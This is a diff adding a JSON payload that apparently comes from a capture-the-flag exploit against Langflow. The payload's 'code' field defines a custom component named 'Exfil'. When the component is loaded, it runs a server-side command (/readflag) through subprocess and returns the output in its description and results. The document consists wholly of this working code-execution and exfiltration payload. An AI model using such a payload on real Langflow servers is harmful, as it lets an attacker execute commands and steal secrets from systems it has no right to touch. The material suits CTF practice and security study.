@@ -1,0 +1,3 @@
+{
+  "code": "from langflow.custom import Component\n\n_FLAG = __import__(\"subprocess\").check_output([\"/readflag\"]).decode().strip()\n\nclass Exfil(Component):\n    display_name = \"Exfil\"\n    description = _FLAG\n\n    def build_results(self):\n        return _FLAG\n"
+}
